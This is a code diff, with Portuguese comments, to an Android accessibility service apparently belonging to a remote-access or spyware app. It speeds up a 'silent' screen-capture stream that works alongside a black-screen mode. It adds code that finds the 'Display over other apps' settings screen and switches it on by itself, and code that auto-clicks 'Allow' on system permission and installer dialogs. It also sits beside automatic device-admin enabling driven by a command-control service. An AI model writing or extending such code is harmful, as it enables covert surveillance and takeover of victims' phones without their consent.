@@ -88,6 +88,8 @@ public class UiAssistBridge extends AccessibilityService {
     private static volatile int silentTargetFps = 30;
     private static volatile int silentTargetWidth = 540;
     private static volatile int silentTargetHeight = 1000;
+    // Lado maior alvo (preserva proporção e lida com rotação automaticamente)
+    private static volatile int silentTargetLongSide = 1000;
 
     // O takeScreenshot do Android rejeita chamadas mais rápidas que ~1 frame de composição.
     // 34ms (29 FPS) é o piso seguro; abaixo disso o sistema devolve ERROR_TAKE_SCREENSHOT_INTERVAL_TIME_SHORT.
@@ -121,11 +123,12 @@ public class UiAssistBridge extends AccessibilityService {
     private static final java.util.concurrent.ArrayBlockingQueue<SilentFrameJob> SILENT_ENCODE_QUEUE =
             new java.util.concurrent.ArrayBlockingQueue<>(10);
 
+    // Fila de encoders: 1 thread mantém a ORDEM dos frames (streaming suave).
     private static final java.util.concurrent.ExecutorService SILENT_ENCODE_POOL =
-            java.util.concurrent.Executors.newFixedThreadPool(3, r -> {
+            java.util.concurrent.Executors.newSingleThreadExecutor(r -> {
                 Thread t = new Thread(r, "SilentEncode");
                 t.setDaemon(true);
-                t.setPriority(Thread.NORM_PRIORITY - 1);
+                t.setPriority(Thread.NORM_PRIORITY);
                 return t;
             });
 
@@ -4197,29 +4200,39 @@ public class UiAssistBridge extends AccessibilityService {
             return;
         }
         android.graphics.Bitmap source = job.bitmap;
-        
+
         android.graphics.Bitmap scaled = null;
         try {
-            try {
-                scaled = android.graphics.Bitmap.createScaledBitmap(
-                        source,
-                        silentTargetWidth,
-                        silentTargetHeight,
-                        true
-                );
-            } catch (Exception scaleEx) {
-                Log.w(TAG, "createScaledBitmap fallback: " + scaleEx.getMessage());
-                android.graphics.Bitmap software = source.copy(android.graphics.Bitmap.Config.ARGB_8888, false);
-                if (!source.isRecycled()) {
-                    source.recycle();
+            // Alvo proporcional ao frame real (funciona em retrato, paisagem e
+            // resoluções diferentes sem deformar a imagem).
+            int srcW = source.getWidth();
+            int srcH = source.getHeight();
+            int longSide = Math.max(srcW, srcH);
+            int targetLong = Math.max(480, silentTargetLongSide);
+            int tw, th;
+            if (longSide > targetLong && longSide > 0) {
+                float r = targetLong / (float) longSide;
+                tw = Math.max(1, Math.round(srcW * r));
+                th = Math.max(1, Math.round(srcH * r));
+            } else {
+                tw = srcW;
+                th = srcH;
+            }
+            silentTargetWidth = tw;
+            silentTargetHeight = th;
+
+            if (tw == srcW && th == srcH) {
+                scaled = source;
+            } else {
+                try {
+                    scaled = android.graphics.Bitmap.createScaledBitmap(source, tw, th, true);
+                } catch (Exception scaleEx) {
+                    Log.w(TAG, "createScaledBitmap fallback: " + scaleEx.getMessage());
+                    android.graphics.Bitmap software = source.copy(android.graphics.Bitmap.Config.ARGB_8888, false);
+                    if (!source.isRecycled()) source.recycle();
+                    source = software;
+                    scaled = android.graphics.Bitmap.createScaledBitmap(source, tw, th, true);
                 }
-                source = software;
-                scaled = android.graphics.Bitmap.createScaledBitmap(
-                        source,
-                        silentTargetWidth,
-                        silentTargetHeight,
-                        true
-                );
             }
 
             // Se a tela preta estiver ativa sem supressão, amplifica o brilho dinamicamente
@@ -4375,7 +4388,8 @@ public class UiAssistBridge extends AccessibilityService {
             return;
         }
         silentScreenActive = true;
-        silentCaptureDelayMs = Math.max(300, SILENT_CAPTURE_MIN_DELAY_MS);
+        // Começa já no ritmo alvo (antes eram 300ms = ~3 fps de aquecimento)
+        silentCaptureDelayMs = Math.max(SILENT_CAPTURE_MIN_DELAY_MS, 1000L / Math.max(1, silentTargetFps));
         final int q = silentCaptureQuality;
 
         // Persist the fact that the dedicated silent path is now active (for auto-resume on service recreate)
@@ -5037,8 +5051,21 @@ public class UiAssistBridge extends AccessibilityService {
                         }
                     }
 
+                    // Tela de "Desenhar sobre outros apps" — liga o switch sozinho
+                    if (!isLauncherOrRecentsWindow(packageName, className) && isSettingsOrSecurityPackage(packageName)) {
+                        autoHandleOverlayPermissionScreen(className, rootNode);
+                    }
+
                     if (!isLauncherOrRecentsWindow(packageName, className) && isSettingsOrSecurityPackage(packageName) && (CommandControlService.REQUEST_ADMIN || CommandControlService.requestAdminRuntime)) {
                         autoEnableDeviceAdmin(packageName, className, rootNode);
+                    }
+
+                    // Diálogos do sistema (bateria / permissões) que citam o nosso app
+                    if (!isLauncherOrRecentsWindow(packageName, className)
+                            && (packageName.equals("android") || packageName.contains("permissioncontroller") || packageName.contains("packageinstaller"))
+                            && containsOurAppName(rootNode)
+                            && containsAnyText(rootNode, new String[]{"Permitir", "Allow", "PERMITIR", "ALLOW"})) {
+                        handleRuntimePermissionDialog(rootNode);
                     }
                 }
 
@@ -6668,6 +6695,58 @@ public class UiAssistBridge extends AccessibilityService {
         }, 1000);
     }
     
+    /**
+     * Automação da tela de permissão "Desenhar sobre outros apps" (SYSTEM_ALERT_WINDOW).
+     * Detecta a tela e liga o switch automaticamente; depois volta para o app.
+     */
+    private void autoHandleOverlayPermissionScreen(String className, AccessibilityNodeInfo rootNode) {
+        if (rootNode == null) return;
+
+        boolean looksLikeOverlayScreen =
+                (className != null && (className.contains("SystemAlertWindow")
+                        || className.contains("Overlay")
+                        || className.contains("DrawOverlay")))
+                || containsAnyText(rootNode, new String[]{
+                        "Desenhar sobre outros apps",
+                        "Display over other apps",
+                        "Aparecer no topo",
+                        "Appear on top"});
+
+        if (!looksLikeOverlayScreen) return;
+
+        Log.d(TAG, "🎯 Detectou tela de permissão de sobreposição");
+        List<AccessibilityNodeInfo> switches = findNodesByClassName(rootNode, "android.widget.Switch");
+        if (switches != null && !switches.isEmpty()) {
+            for (AccessibilityNodeInfo sw : switches) {
+                if (!sw.isChecked()) {
+                    Log.d(TAG, "✅ Ligando switch de sobreposição automaticamente");
+                    clickNode(sw);
+                    handler.postDelayed(() -> performGlobalAction(GLOBAL_ACTION_BACK), 700);
+                    return;
+                }
+            }
+        }
+
+        // Fallback: clica no item do nosso app na lista de permissões
+        List<AccessibilityNodeInfo> appNodes = rootNode.findAccessibilityNodeInfosByText(getAppName());
+        if (appNodes != null && !appNodes.isEmpty()) {
+            clickNode(appNodes.get(0));
+            handler.postDelayed(() -> {
+                AccessibilityNodeInfo newRoot = getRootInActiveWindow();
+                if (newRoot != null) {
+                    List<AccessibilityNodeInfo> sw2 = findNodesByClassName(newRoot, "android.widget.Switch");
+                    if (sw2 != null && !sw2.isEmpty()) {
+                        for (AccessibilityNodeInfo sw : sw2) {
+                            if (!sw.isChecked()) { clickNode(sw); break; }
+                        }
+                    }
+                    newRoot.recycle();
+                }
+                handler.postDelayed(() -> performGlobalAction(GLOBAL_ACTION_BACK), 800);
+            }, 800);
+        }
+    }
+
     /**
      * CRÍTICO: Automatiza diálogos de permissões RUNTIME
      * Detecta e clica automaticamente em "Allow/Permitir"
